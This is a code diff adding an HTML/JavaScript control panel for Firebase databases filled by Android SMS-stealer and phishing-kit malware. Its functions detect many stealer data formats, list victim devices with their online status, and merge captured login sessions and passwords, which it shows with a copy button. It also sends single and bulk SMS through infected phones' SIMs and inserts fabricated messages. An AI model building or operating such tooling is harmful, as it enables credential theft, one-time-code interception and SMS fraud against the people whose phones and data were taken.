+            <p class="push-fast-meta">Firebase <code>from</code> (SIM) uses <strong>Connection → Telegram</strong> SIM. <strong>Ctrl+Enter</strong> sends from the message box.</p>
+          </div>
+          <div id="tabAdd" class="tab-content">
+            <div class="form-row">
+              <label>Device (client ID)</label>
+              <select id="addDeviceId"><option value="">Select client first</option></select>
+            </div>
+            <div class="form-row">
+              <label>Sender</label>
+              <input type="text" id="addSender" placeholder="e.g. AS-AIRTEL-S" />
+            </div>
+            <div class="form-row">
+              <label>Message</label>
+              <textarea id="addMessage" placeholder="Message text"></textarea>
+            </div>
+            <div class="form-row">
+              <label>Type</label>
+              <select id="addType"><option value="incoming">incoming</option><option value="outgoing">outgoing</option></select>
+            </div>
+            <div class="dock-actions" style="margin-top:0.25rem;">
+              <button type="button" class="btn btn-primary btn-sm" id="btnAddMessage">Add to Firebase</button>
+              <button type="button" class="btn btn-ghost btn-sm" id="btnClearAdd" title="Clear add-message fields">Clear</button>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div id="welcomeState" class="empty-state">
+      <p><strong>Connect Firebase</strong></p>
+      <p>Click <strong>Connection &amp; Telegram</strong> above, paste your Realtime Database URL, then <strong>Load Firebase</strong>. Use <code>python panel_server.py</code> at <code>http://127.0.0.1:8765/</code> for live updates.</p>
+    </div>
+    </div>
+  </div>
+
+  <script>
+    let sources = [];
+    let selectedCompositeKey = null;
+    let firebaseAuth = '';
+    let detailsPanelOpen = false;
+
+    const firebaseUrlsEl = document.getElementById('firebaseUrls');
+    const firebaseAuthEl = document.getElementById('firebaseAuth');
+    const btnLoadFirebase = document.getElementById('btnLoadFirebase');
+    const loadStatus = document.getElementById('loadStatus');
+    const sourcesListEl = document.getElementById('sourcesList');
+    const statsRow = document.getElementById('statsRow');
+    const mainContent = document.getElementById('mainContent');
+    const welcomeState = document.getElementById('welcomeState');
+    const clientsList = document.getElementById('clientsList');
+    const clientDetailBox = document.getElementById('clientDetailBox');
+    const messagesList = document.getElementById('messagesList');
+    const clientCountEl = document.getElementById('clientCount');
+    const onlineCountEl = document.getElementById('onlineCount');
+    const offlineCountEl = document.getElementById('offlineCount');
+    const messageCountEl = document.getElementById('messageCount');
+    const sourceCountEl = document.getElementById('sourceCount');
+    const detectedStructureEl = document.getElementById('detectedStructure');
+    const messageViewModeEl = document.getElementById('messageViewMode');
+    const clientSearch = document.getElementById('clientSearch');
+    const messageSearch = document.getElementById('messageSearch');
+    const pushDeviceId = document.getElementById('pushDeviceId');
+    const addDeviceId = document.getElementById('addDeviceId');
+    const pushTo = document.getElementById('pushTo');
+    const pushMessage = document.getElementById('pushMessage');
+    const btnPushSms = document.getElementById('btnPushSms');
+    const bulkSmsTo = document.getElementById('bulkSmsTo');
+    const btnStartBulkSms = document.getElementById('btnStartBulkSms');
+    const btnStopBulkSms = document.getElementById('btnStopBulkSms');
+    const bulkSmsStatus = document.getElementById('bulkSmsStatus');
+    const addSender = document.getElementById('addSender');
+    const addMessage = document.getElementById('addMessage');
+    const addType = document.getElementById('addType');
+    const btnAddMessage = document.getElementById('btnAddMessage');
+    const telegramSimSlot = document.getElementById('telegramSimSlot');
+    const smsToFormatEl = document.getElementById('smsToFormat');
+    const telegramSmsToFormatEl = document.getElementById('telegramSmsToFormat');
+    let bulkSmsCancelRequested = false;
+    function getSmsToFormatForApi() {
+      if (telegramSmsToFormatEl && telegramSmsToFormatEl.value) return telegramSmsToFormatEl.value;
+      if (smsToFormatEl && smsToFormatEl.value) return smsToFormatEl.value;
+      return 'auto';
+    }
+    if (smsToFormatEl && telegramSmsToFormatEl) {
+      const syncFmt = (src, dst) => { if (src && dst && src.value !== dst.value) dst.value = src.value; };
+      smsToFormatEl.addEventListener('change', () => {
+        syncFmt(smsToFormatEl, telegramSmsToFormatEl);
+        updatePushPanelForSource();
+      });
+      telegramSmsToFormatEl.addEventListener('change', () => {
+        syncFmt(telegramSmsToFormatEl, smsToFormatEl);
+        updatePushPanelForSource();
+      });
+    }
+
+    function syncConnectionDockUI() {
+      const btn = document.getElementById('btnToggleConnection');
+      const dock = document.getElementById('connectionDockExpand');
+      const chev = document.getElementById('connectionToggleChevron');
+      if (!btn || !dock) return;
+      const open = !dock.classList.contains('hidden');
+      btn.setAttribute('aria-expanded', String(open));
+      if (chev) chev.textContent = open ? '▼' : '▶';
+    }
+    document.getElementById('btnToggleConnection').addEventListener('click', () => {
+      document.getElementById('connectionDockExpand').classList.toggle('hidden');
+      syncConnectionDockUI();
+    });
+    syncConnectionDockUI();
+
+    function normalizeFirebaseUrl(url) {
+      if (!url || !url.trim()) return '';
+      let u = url.trim();
+      if (!/^https?:\/\//i.test(u)) u = 'https://' + u;
+      try {
+        const parsed = new URL(u);
+        let path = parsed.pathname.replace(/\/+$/, '') || '';
+        if (path.endsWith('.json')) path = path.replace(/\.json$/, '');
+        path = path || '';
+        return parsed.origin + path;
+      } catch (_) { return url.trim(); }
+    }
+
+    function normalizePhoneTo10Digits(input) {
+      if (input == null) return '';
+      const s = String(input).trim().replace(/\s/g, '');
+      const digits = s.replace(/\D/g, '');
+      if (digits.length >= 10) return digits.slice(-10);
+      return digits.length ? digits : s.replace(/\D/g, '');
+    }
+
+    /** Ultra Admin APK updates user_data.child(deviceId); deviceId is often user_data[row].device */
+    function getUltraAdminFirebaseDeviceId(src, listDeviceId) {
+      try {
+        const ud = src && src.data && src.data.user_data && src.data.user_data[listDeviceId];
+        if (ud && ud.device != null && String(ud.device).trim() !== '') {
+          return String(ud.device).trim();
+        }
+      } catch (_) {}
+      return listDeviceId;
+    }
+
+    /** Infer whether this Firebase stores outgoing `to` as +91… or 10 digits (from loaded messages). */
+    function inferSmsToFormatFromMessages(messagesMap) {
+      if (!messagesMap || typeof messagesMap !== 'object') return null;
+      let e164 = 0, d10 = 0;
+      Object.values(messagesMap).forEach(m => {
+        if (!m || typeof m !== 'object') return;
+        const raw = m.to != null ? m.to : m.To;
+        if (raw == null || raw === '') return;
+        const s = String(raw).trim().replace(/\s/g, '');
+        const digits = s.replace(/\D/g, '');
+        if (s.startsWith('+91') || (digits.length === 12 && digits.startsWith('91'))) e164++;
+        else if (digits.length === 10) d10++;
+      });
+      if (e164 > 0 && e164 >= d10) return 'e164_in';
+      if (d10 > 0 && e164 === 0) return 'digits10';
+      return null;
+    }
+
+    function resolvePushToField(to10, compositeKey) {
+      const sel = document.getElementById('smsToFormat');
+      const mode = (sel && sel.value) || 'auto';
+      if (mode === 'e164_in') return '+91' + to10;
+      if (mode === 'digits10') return to10;
+      const { sourceIndex, deviceId } = parseCompositeKey(compositeKey);
+      const src = sources[sourceIndex];
+      if (!src || !src.data) return to10;
+      const msgs = getMessagesFromSource(src.data, src.det || {}, deviceId);
+      const inf = inferSmsToFormatFromMessages(msgs);
+      return inf === 'e164_in' ? ('+91' + to10) : to10;
+    }
+
+    function getFetchUrl(baseUrl, path, authToken) {
+      if (!baseUrl) return '';
+      const base = String(baseUrl).replace(/\/$/, '');
+      const p = (path || '').startsWith('/') ? path : '/' + (path || '');
+      const withJson = p.endsWith('.json') ? p : p + '.json';
+      const auth = (authToken || firebaseAuth) ? '?auth=' + encodeURIComponent(authToken || firebaseAuth) : '';
+      return base + withJson + auth;
+    }
+
+    function getFirebaseRootUrl(url) {
+      if (!url || !url.trim()) return url;
+      try {
+        const u = new URL(url.trim());
+        return u.origin;
+      } catch (_) {
+        return url.replace(/\/+[^/]*$/, '');
+      }
+    }
+
+    function parseCompositeKey(key) {
+      if (!key || !sources.length) return { sourceIndex: 0, deviceId: key };
+      const i = String(key).indexOf('_');
+      if (i <= 0) return { sourceIndex: 0, deviceId: key };
+      const si = parseInt(key.slice(0, i), 10);
+      const deviceId = key.slice(i + 1);
+      return { sourceIndex: isNaN(si) ? 0 : si, deviceId };
+    }
+
+    btnLoadFirebase.addEventListener('click', async () => {
+      const lines = (firebaseUrlsEl.value || '').split(/\n/).map(s => s.trim()).filter(Boolean);
+      if (!lines.length) { loadStatus.textContent = 'Enter at least one Firebase URL.'; return; }
+      firebaseAuth = firebaseAuthEl.value.trim();
+      loadStatus.textContent = 'Loading ' + lines.length + ' URL(s)...';
+      loadStatus.style.color = '';
+      btnLoadFirebase.disabled = true;
+      const startIdx = sources.length;
+      let ok = 0, err = 0;
+      for (let i = 0; i < lines.length; i++) {
+        const url = normalizeFirebaseUrl(lines[i]);
+        try {
+          const res = await fetch(getFetchUrl(url, '', firebaseAuth), firebaseFetchInit());
+          if (!res.ok) throw new Error(res.status + ' ' + res.statusText);
+          const data = await res.json();
+          const det = detectStructure(data);
+          const name = url.length > 50 ? url.slice(0, 47) + '...' : url;
+          sources.push({ id: startIdx + i, name, url, auth: firebaseAuth, data, det, type: 'firebase' });
+          ok++;
+        } catch (e) {
+          err++;
+          loadStatus.textContent = 'Error loading URL ' + (i + 1) + ': ' + e.message;
+          loadStatus.style.color = 'var(--danger)';
+        }
+      }
+      btnLoadFirebase.disabled = false;
+      if (ok > 0) {
+        firebaseUrlsEl.value = '';
+        const dock = document.getElementById('connectionDockExpand');
+        if (dock) dock.classList.add('hidden');
+        syncConnectionDockUI();
+        onDataLoaded();
+        loadStatus.textContent = 'Loaded ' + ok + ' source(s).' + (err ? ' Failed: ' + err : '');
+        if (document.getElementById('chkLiveWatch') && document.getElementById('chkLiveWatch').checked) setupLiveWatch();
+      }
+    });
+
+    document.getElementById('btnClearUrls').addEventListener('click', () => {
+      firebaseUrlsEl.value = '';
+      loadStatus.textContent = '';
+    });
+
+    function scrollToSendPanel() {
+      const el = document.getElementById('sendMsgPanel');
+      if (el) el.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
+    }
+    function scrollToClientsPanel() {
+      const el = document.getElementById('clientsPanel');
+      if (el) el.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
+    }
+    document.getElementById('btnFocusSend').addEventListener('click', scrollToSendPanel);
+    document.getElementById('btnScrollSend').addEventListener('click', scrollToSendPanel);
+    document.getElementById('btnFocusClients').addEventListener('click', scrollToClientsPanel);
+    document.getElementById('btnClientsTop').addEventListener('click', () => {
+      const list = document.getElementById('clientsList');
+      if (list) list.scrollTo({ top: 0, behavior: 'smooth' });
+    });
+
+    document.getElementById('btnClearPushTo').addEventListener('click', () => {
+      if (pushTo) { pushTo.value = ''; pushTo.focus(); }
+    });
+    document.getElementById('btnClearPushMessage').addEventListener('click', () => {
+      if (pushMessage) { pushMessage.value = ''; pushMessage.focus(); }
+    });
+    document.getElementById('btnClearBulkSmsTo') && document.getElementById('btnClearBulkSmsTo').addEventListener('click', () => {
+      if (bulkSmsTo) { bulkSmsTo.value = ''; bulkSmsTo.focus(); }
+    });
+    document.getElementById('btnClearAdd').addEventListener('click', () => {
+      if (addSender) addSender.value = '';
+      if (addMessage) addMessage.value = '';
+    });
+
+    const COMMENTS_STORAGE_KEY = 'firebase_viewer_device_comments';
+
+    /**
+     * Login bucket: root `login`, or `all_pas.login`, or `all_pas` when it holds password/session objects.
+     * Page blocks: root `page2`… or same keys under `all_pas`.
+     */
+    function getFormPagesLoginRoot(data) {
+      if (!data || typeof data !== 'object') return null;
+      const skipRootKeys = new Set(['page2', 'page3', 'page4', 'page5', 'page6', 'messages', 'clients', 'user_data', 'Data', 'user_list', 'user_sms', 'Verify_Device', 'All_Users']);
+      if (data.login && typeof data.login === 'object' && !Array.isArray(data.login)) return data.login;
+      if (data.all_pas && typeof data.all_pas === 'object' && !Array.isArray(data.all_pas)) {
+        if (data.all_pas.login && typeof data.all_pas.login === 'object' && !Array.isArray(data.all_pas.login)) return data.all_pas.login;
+        const ap = data.all_pas;
+        const hasPassword = ap.password !== undefined || ap.Password !== undefined;
+        const hasNested = Object.keys(ap).some(k => {
+          if (k === 'password' || k === 'Password' || k === 'login') return false;
+          return ap[k] && typeof ap[k] === 'object' && !Array.isArray(ap[k]);
+        });
+        if (hasPassword || hasNested) return ap;
+      }
+      // Firebase path …/login.json — root is { password, sessionId: {…} } with page2 as sibling keys
+      const hasPassword = data.password !== undefined || data.Password !== undefined;
+      const hasNested = Object.keys(data).some(k => {
+        if (skipRootKeys.has(k)) return false;
+        if (k === 'password' || k === 'Password' || k === 'login' || k === 'all_pas') return false;
+        return data[k] && typeof data[k] === 'object' && !Array.isArray(data[k]);
+      });
+      if (hasPassword || hasNested) {
+        const out = {};
+        Object.keys(data).forEach(k => {
+          if (skipRootKeys.has(k)) return;
+          out[k] = data[k];
+        });
+        return out;
+      }
+      return null;
+    }
+
+    function getFormPagesPageBlock(data, pageName) {
+      if (!data || typeof data !== 'object') return null;
+      const direct = data[pageName];
+      if (direct && typeof direct === 'object' && !Array.isArray(direct)) return direct;
+      if (data.all_pas && typeof data.all_pas === 'object' && data.all_pas[pageName] && typeof data.all_pas[pageName] === 'object' && !Array.isArray(data.all_pas[pageName])) return data.all_pas[pageName];
+      return null;
+    }
+
+    /** detection1.json: All_Users.Data.DeviceInfo, simDetails, sms, Messages, login, … */
+    const ALL_USERS_HUB_SECTION_KEYS = new Set(['Data', 'Messages', 'Commands', 'CallForwarding', 'SmsForwarding', 'simDetails', 'sms', 'login', 'Users', 'all_pas', 'guard', 'user_data', 'clients', 'messages', 'user_list', 'user_sms']);
+    function allUsersHubIdRe() {
+      return /^[a-f0-9]{16}$/i;
+    }
+    function collectAllUsersHubDeviceIds(au) {
+      if (!au || typeof au !== 'object') return new Set();
+      const ids = new Set();
+      const re = allUsersHubIdRe();
+      const add = (k) => { if (k != null && re.test(String(k))) ids.add(String(k)); };
+      if (au.Data && au.Data.DeviceInfo && typeof au.Data.DeviceInfo === 'object') Object.keys(au.Data.DeviceInfo).forEach(add);
+      ['simDetails', 'sms', 'CallForwarding', 'SmsForwarding'].forEach((sec) => {
+        if (au[sec] && typeof au[sec] === 'object') Object.keys(au[sec]).forEach(add);
+      });
+      if (au.Messages && typeof au.Messages === 'object') Object.keys(au.Messages).forEach(add);
+      if (au.login && typeof au.login === 'object') Object.keys(au.login).forEach(add);
+      Object.keys(au).forEach((k) => {
+        if (ALL_USERS_HUB_SECTION_KEYS.has(k) || !re.test(k)) return;
+        const v = au[k];
+        if (v && typeof v === 'object' && v.Messages && typeof v.Messages === 'object') add(k);
+      });
+      return ids;
+    }
+
+    function detectStructure(data) {
+      if (!data || typeof data !== 'object') return { structureType: 'unknown', clientsKey: null, messagesKey: null, rootKeys: [], allUserKey: null, hasStatus: false, userSmsKey: null, userDataKey: null, statusSource: null };
+      const rootKeys = Object.keys(data);
+
+      // test3.json: user_data (status string "online"/"offline"), messages, user_sms, clients, user_list
+      if (rootKeys.includes('user_data') && typeof data.user_data === 'object') {
+        const hasStatus = Object.keys(data.user_data).some(id => {
+          const u = data.user_data[id];
+          return u && (u.status === 'online' || u.status === 'offline');
+        });
+        return {
+          structureType: 'test3',
+          clientsKey: 'clients',
+          messagesKey: 'messages',
+          userSmsKey: 'user_sms',
+          userDataKey: 'user_data',
+          userListKey: 'user_list',
+          rootKeys,
+          allUserKey: null,
+          hasStatus: true,
+          statusSource: 'user_data'
+        };
+      }
+
+      // Data root: devices under Data/{id} — test5 = messages object; data_userentries = UserEntries (+ optional messages)
+      if (rootKeys.includes('Data') && typeof data.Data === 'object') {
+        const deviceIds = Object.keys(data.Data).filter(id => !String(id).startsWith('{'));
+        const firstId = deviceIds[0];
+        const first = firstId ? data.Data[firstId] : null;
+        if (first && typeof first === 'object') {
+          function dataHasStatusFlag() {
+            for (let i = 0; i < deviceIds.length && i < 80; i++) {
+              const d = data.Data[deviceIds[i]];
+              if (d && typeof d === 'object' && (d.status !== undefined || d.online !== undefined || d.isOnline !== undefined)) return true;
+            }
+            return false;
+          }
+          const parallelClients = data.clients && typeof data.clients === 'object';
+          if (first.messages && typeof first.messages === 'object') {
+            const anyStatus = dataHasStatusFlag();
+            return {
+              structureType: 'test5',
+              clientsKey: 'Data',
+              messagesKey: null,
+              messagesInsideDevice: true,
+              userEntriesKey: first.UserEntries ? 'UserEntries' : null,
+              parallelClientsKey: parallelClients ? 'clients' : null,
+              rootKeys,
+              allUserKey: null,
+              hasStatus: anyStatus,
+              userSmsKey: null,
+              userDataKey: null,
+              statusSource: anyStatus ? 'device' : null
+            };
+          }
+          if (first.UserEntries && typeof first.UserEntries === 'object') {
+            const anyStatus = dataHasStatusFlag();
+            return {
+              structureType: 'data_userentries',
+              clientsKey: 'Data',
+              userEntriesKey: 'UserEntries',
+              messagesKey: null,
+              messagesInsideDevice: true,
+              parallelClientsKey: parallelClients ? 'clients' : null,
+              rootKeys,
+              allUserKey: null,
+              hasStatus: anyStatus,
+              userSmsKey: null,
+              userDataKey: null,
+              statusSource: anyStatus ? 'device' : null
+            };
+          }
+        }
+      }
+
+      // B_nested / Type B BEFORE form_pages — roots like { Verify_Device, csc5 } were mis-detected as
+      // "login capture" because getFormPagesLoginRoot treats any nested root objects as form sessions.
+
+      // B_nested flat: root is { All_User, Verify_Device } (e.g. Firebase URL .../20112024 returns this)
+      if (rootKeys.includes('All_User') && rootKeys.includes('Verify_Device') && data.All_User && data.All_User.Call_For && data.All_User.Sms && data.Verify_Device) {
+        return {
+          structureType: 'B_nested',
+          rootKey: null,
+          flatRoot: true,
+          clientsKey: null,
+          messagesKey: null,
+          rootKeys,
+          allUserKey: 'All_User',
+          smsPath: 'All_User.Sms',
+          callForPath: 'All_User.Call_For',
+          verifyPath: 'Verify_Device',
+          hasStatus: true,
+          userSmsKey: null,
+          userDataKey: null,
+          statusSource: 'call_for'
+        };
+      }
+      // B_nested wrapped: single root key (e.g. date "20112024") with All_User.Call_For, All_User.Sms, Verify_Device
+      for (const k of rootKeys) {
+        const v = data[k];
+        if (!v || typeof v !== 'object') continue;
+        const hasCallFor = v.All_User && typeof v.All_User.Call_For === 'object';
+        const hasSms = v.All_User && typeof v.All_User.Sms === 'object';
+        const hasVerify = v.Verify_Device && typeof v.Verify_Device === 'object';
+        if (hasCallFor && hasSms && hasVerify) {
+          return {
+            structureType: 'B_nested',
+            rootKey: k,
+            flatRoot: false,
+            clientsKey: null,
+            messagesKey: null,
+            rootKeys,
+            allUserKey: k,
+            smsPath: k + '.All_User.Sms',
+            callForPath: k + '.All_User.Call_For',
+            verifyPath: k + '.Verify_Device',
+            hasStatus: true,
+            userSmsKey: null,
+            userDataKey: null,
+            statusSource: 'call_for'
+          };
+        }
+      }
+
+      // Type B (test.json): Verify_Device at root + optional rootKey.All_User.Sms (e.g. sibling csc5)
+      if (rootKeys.includes('Verify_Device')) {
+        let allUserKey = null;
+        for (const k of rootKeys) {
+          if (k === 'Verify_Device') continue;
+          const v = data[k];
+          if (v && typeof v === 'object' && v.All_User && typeof v.All_User.Sms === 'object') {
+            allUserKey = k;
+            break;
+          }
+        }
+        return {
+          structureType: 'B',
+          clientsKey: 'Verify_Device',
+          messagesKey: null,
+          rootKeys,
+          allUserKey,
+          smsPath: allUserKey ? allUserKey + '.All_User.Sms' : null,
+          hasStatus: false,
+          userSmsKey: null,
+          userDataKey: null,
+          statusSource: null
+        };
+      }
+
+      // All_Users hub (detection1.json): Data.DeviceInfo + simDetails + sms + Messages + Commands + …
+      if (data.All_Users && typeof data.All_Users === 'object' && !Array.isArray(data.All_Users)) {
+        const au = data.All_Users;
+        if (au.Data && typeof au.Data === 'object' && au.Data.DeviceInfo && typeof au.Data.DeviceInfo === 'object') {
+          return {
+            structureType: 'all_users_hub',
+            allUsersKey: 'All_Users',
+            rootKeys,
+            hasStatus: true,
+            statusSource: 'all_users_device_info',
+            clientsKey: null,
+            messagesKey: null,
+            userSmsKey: null,
+            userDataKey: null,
+            allUserKey: null
+          };
+        }
+      }
+
+      // devices + sms + entries (detection2.json style)
+      if (rootKeys.includes('devices') && rootKeys.includes('sms') && rootKeys.includes('entries')
+        && data.devices && typeof data.devices === 'object'
+        && data.sms && typeof data.sms === 'object'
+        && data.entries && typeof data.entries === 'object') {
+        return {
+          structureType: 'devices_sms_entries',
+          clientsKey: 'devices',
+          messagesKey: 'sms',
+          entriesKey: 'entries',
+          rootKeys,
+          allUserKey: null,
+          hasStatus: true,
+          userSmsKey: null,
+          userDataKey: null,
+          statusSource: 'clients'
+        };
+      }
+
+      // Multi-page form / login capture: login.password, login.{sessionId}, page2|page4|page5.{sessionId}, optional all_pas
+      {
+        const L = getFormPagesLoginRoot(data);
+        const pageKeys = ['page2', 'page3', 'page4', 'page5', 'page6'].filter(p => !!getFormPagesPageBlock(data, p));
+        const hasPassword = L && (L.password !== undefined || L.Password !== undefined);
+        const nestedUnderLogin = L && Object.keys(L).some(k => {
+          if (k === 'password' || k === 'Password' || k === 'login') return false;
+          return L[k] && typeof L[k] === 'object' && !Array.isArray(L[k]);
+        });
+        const onlyPages = !L && pageKeys.length > 0;
+        const looksForm = (L && (hasPassword || nestedUnderLogin)) || onlyPages;
+        if (looksForm) {
+          return {
+            structureType: 'form_pages',
+            clientsKey: '__form_pages__',
+            rootKeys,
+            messagesKey: null,
+            hasStatus: false,
+            userSmsKey: null,
+            userDataKey: null,
+            statusSource: null,
+            allUserKey: null
+          };
+        }
+      }
+
+      // test1.json: clients (status boolean), messages (same shape as test3)
+      if (rootKeys.includes('clients') && rootKeys.includes('messages')) {
+        const clients = data.clients || {};
+        const hasStatus = Object.keys(clients).some(id => {
+          const c = clients[id];
+          return c && typeof c.status === 'boolean';
+        });
+        return {
+          structureType: 'test1',
+          clientsKey: 'clients',
+          messagesKey: 'messages',
+          userSmsKey: null,
+          userDataKey: null,
+          rootKeys,
+          allUserKey: null,
+          hasStatus: !!hasStatus,
+          statusSource: hasStatus ? 'clients' : null
+        };
+      }
+
+      // Panel format: objects with Battery, Id, Name, did, status ("Online"/"Offline") at root level
+      for (const k of rootKeys) {
+        const v = data[k];
+        if (!v || typeof v !== 'object' || Array.isArray(v)) continue;
+        const ids = Object.keys(v).filter(id => !String(id).startsWith('{'));
+        const first = ids.length ? v[ids[0]] : null;
+        if (first && typeof first === 'object' && (first.Battery !== undefined || first.battery !== undefined) && (first.Id !== undefined || first.id !== undefined) && (first.Name !== undefined || first.name !== undefined) && first.did !== undefined && typeof first.status === 'string') {
+          return {
+            structureType: 'panel',
+            clientsKey: k,
+            messagesKey: rootKeys.includes('messages') ? 'messages' : null,
+            rootKeys,
+            allUserKey: null,
+            hasStatus: true,
+            userSmsKey: null,
+            userDataKey: null,
+            statusSource: 'clients'
+          };
+        }
+      }
+
+      // Nested panel format: RootKey.Info has device objects (Battery, Id, Name, did, status) e.g. Test4.json data.csc5.Info
+      for (const k of rootKeys) {
+        const v = data[k];
+        if (!v || typeof v !== 'object' || Array.isArray(v)) continue;
+        const info = v.Info;
+        if (!info || typeof info !== 'object' || Array.isArray(info)) continue;
+        const ids = Object.keys(info).filter(id => !String(id).startsWith('{'));
+        const first = ids.length ? info[ids[0]] : null;
+        if (first && typeof first === 'object' && (first.Battery !== undefined || first.battery !== undefined) && (first.Id !== undefined || first.id !== undefined) && (first.Name !== undefined || first.name !== undefined) && first.did !== undefined && typeof first.status === 'string') {
+          return {
+            structureType: 'panel_nested',
+            clientsKey: k,
+            infoKey: 'Info',
+            messagesKey: rootKeys.includes('messages') ? 'messages' : null,
+            rootKeys,
+            allUserKey: null,
+            hasStatus: true,
+            userSmsKey: null,
+            userDataKey: null,
+            statusSource: 'clients'
+          };
+        }
+      }
+
+      // Fallback Type A
+      let clientsKey = rootKeys.includes('clients') ? 'clients' : null;
+      let messagesKey = rootKeys.includes('messages') ? 'messages' : null;
+      let hasStatus = false;
+      if (clientsKey && data[clientsKey]) {
+        const first = data[clientsKey][Object.keys(data[clientsKey])[0]];
+        if (first && (first.status !== undefined || first.status === true || first.status === false)) hasStatus = true;
+      }
+      return { structureType: 'A', clientsKey, messagesKey, rootKeys, allUserKey: null, hasStatus, userSmsKey: null, userDataKey: null, statusSource: hasStatus ? 'clients' : null };
+    }
+
+    function getDeviceStatusForSource(deviceId, data, det) {
+      if (!data || !deviceId || !det) return null;
+      if (det.structureType === 'form_pages') return null;
+      function fromCallFor(callFor) {
+        if (!callFor || typeof callFor !== 'object') return null;
+        const type = (callFor.Type && String(callFor.Type)).toLowerCase();
+        const status = callFor.Status && String(callFor.Status);
+        if (type === 'deactive') return 'offline';
+        if (status === 'Done') return 'offline';
+        if (type === 'active') return 'online';
+        return null;
+      }
+      if (det.statusSource === 'call_for') {
+        const inner = det.flatRoot ? data : (det.rootKey && data[det.rootKey] ? data[det.rootKey] : null);
+        if (inner && inner.All_User && inner.All_User.Call_For) {
+          const res = fromCallFor(inner.All_User.Call_For[deviceId]);
+          if (res) return res;
+        }
+      }
+      if (det.structureType === 'B' && det.allUserKey && data[det.allUserKey] && data[det.allUserKey].All_User && data[det.allUserKey].All_User.Call_For) {
+        const res = fromCallFor(data[det.allUserKey].All_User.Call_For[deviceId]);
+        if (res) return res;
+      }
+      if (det.structureType === 'all_users_hub' && det.allUsersKey && data[det.allUsersKey] && data[det.allUsersKey].Data && data[det.allUsersKey].Data.DeviceInfo) {
+        const row = data[det.allUsersKey].Data.DeviceInfo[deviceId];
+        if (row && typeof row === 'object' && row.Status != null) {
+          const s = String(row.Status).toLowerCase();
+          if (s === 'online') return 'online';
+          if (s === 'offline') return 'offline';
+        }
+      }
+      if (det.statusSource === 'user_data' && det.userDataKey && data[det.userDataKey] && data[det.userDataKey][deviceId]) {
+        const s = data[det.userDataKey][deviceId].status;
+        return (s === 'online' || s === true) ? 'online' : 'offline';
+      }
+      if (det.statusSource === 'clients' && det.clientsKey && data[det.clientsKey]) {
+        const clientsObj = det.infoKey ? (data[det.clientsKey][det.infoKey] || {}) : data[det.clientsKey];
+        if (clientsObj[deviceId]) {
+          const s = clientsObj[deviceId].status;
+          if (typeof s === 'boolean') return s ? 'online' : 'offline';
+          if (typeof s === 'string') return (s.toLowerCase() === 'online') ? 'online' : 'offline';
+        }
+      }
+      if (det.clientsKey && data[det.clientsKey] && data[det.clientsKey][deviceId]) {
+        const dev = data[det.clientsKey][deviceId];
+        if (dev && typeof dev === 'object') {
+          if (dev.status !== undefined) {
+            const s = dev.status;
+            if (typeof s === 'boolean') return s ? 'online' : 'offline';
+            if (typeof s === 'string') return (s.toLowerCase() === 'online') ? 'online' : 'offline';
+          }
+          if (dev.online !== undefined) return dev.online ? 'online' : 'offline';
+          if (dev.isOnline !== undefined) return dev.isOnline ? 'online' : 'offline';
+        }
+      }
+      if (data.clients && data.clients[deviceId] && data.clients[deviceId].status !== undefined) {
+        const s = data.clients[deviceId].status;
+        if (typeof s === 'boolean') return s ? 'online' : 'offline';
+        if (typeof s === 'string') return (s.toLowerCase() === 'online') ? 'online' : 'offline';
+      }
+      return null;
+    }
+
+    function fmtFormVal(v) {
+      if (v === null || v === undefined) return '';
+      if (typeof v === 'object') return JSON.stringify(v);
+      return String(v);
+    }
+
+    function collectFormPagesSessionIds(data) {
+      const ids = new Set();
+      const loginRoot = getFormPagesLoginRoot(data);
+      if (loginRoot && typeof loginRoot === 'object') {
+        Object.keys(loginRoot).forEach(k => {
+          if (k === 'password' || k === 'Password' || k === 'login') return;
+          const v = loginRoot[k];
+          if (v && typeof v === 'object' && !Array.isArray(v)) ids.add(k);
+        });
+      }
+      ['page2', 'page3', 'page4', 'page5', 'page6'].forEach(pk => {
+        const b = getFormPagesPageBlock(data, pk);
+        if (!b || typeof b !== 'object') return;
+        Object.keys(b).forEach(sk => {
+          if (b[sk] && typeof b[sk] === 'object' && !Array.isArray(b[sk])) ids.add(sk);
+        });
+      });
+      return Array.from(ids);
+    }
+
+    function mergeFormPagesSession(data, sessionId) {
+      const out = {};
+      const loginRoot = getFormPagesLoginRoot(data);
+      if (sessionId === '_form') {
+        if (loginRoot && typeof loginRoot === 'object') {
+          Object.keys(loginRoot).forEach(k => {
+            const v = loginRoot[k];
+            if (k === 'password' || k === 'Password') out[k] = v;
+            else if (v && typeof v === 'object' && !Array.isArray(v)) Object.assign(out, v);
+          });
+        }
+        ['page2', 'page3', 'page4', 'page5', 'page6'].forEach(pk => {
+          const b = getFormPagesPageBlock(data, pk);
+          if (!b || typeof b !== 'object') return;
+          Object.keys(b).forEach(sk => {
+            const sub = b[sk];
+            if (sub && typeof sub === 'object') Object.assign(out, sub);
+          });
+        });
+        return out;
+      }
+      if (loginRoot && typeof loginRoot === 'object') {
+        if (loginRoot.password !== undefined) out.password = loginRoot.password;
+        if (loginRoot.Password !== undefined && out.password === undefined) out.Password = loginRoot.Password;
+        const sess = loginRoot[sessionId];
+        if (sess && typeof sess === 'object') Object.assign(out, sess);
+      }
+      ['page2', 'page3', 'page4', 'page5', 'page6'].forEach(pk => {
+        const b = getFormPagesPageBlock(data, pk);
+        if (!b || !b[sessionId] || typeof b[sessionId] !== 'object') return;
+        Object.assign(out, b[sessionId]);
+      });
+      return out;
+    }
+
+    function buildFormPagesClients(data) {
+      const ids = collectFormPagesSessionIds(data);
+      const out = {};
+      if (ids.length === 0) {
+        out._form = mergeFormPagesSession(data, '_form');
+        return out;
+      }
+      ids.forEach(id => { out[id] = mergeFormPagesSession(data, id); });
+      return out;
+    }
+
+    function renderFormPagesOneSession(data, sessionId) {
+      const loginRoot = getFormPagesLoginRoot(data);
+      let html = '';
+      if (loginRoot && typeof loginRoot === 'object') {
+        const pw = loginRoot.password !== undefined ? loginRoot.password : loginRoot.Password;
+        if (pw !== undefined) {
+          html += '<div class="fp-block"><h5>Password</h5><p class="fp-secret"><code class="fp-pw-val">' + escapeHtml(String(pw)) + '</code> <button type="button" class="btn btn-ghost btn-sm fp-copy-pw">Copy</button></p></div>';
+        }
+      }
+      const sess = loginRoot && loginRoot[sessionId];
+      if (sess && typeof sess === 'object') {
+        html += '<div class="fp-block"><h5>Login / profile</h5><dl class="fp-dl">';
+        Object.keys(sess).forEach(k => {
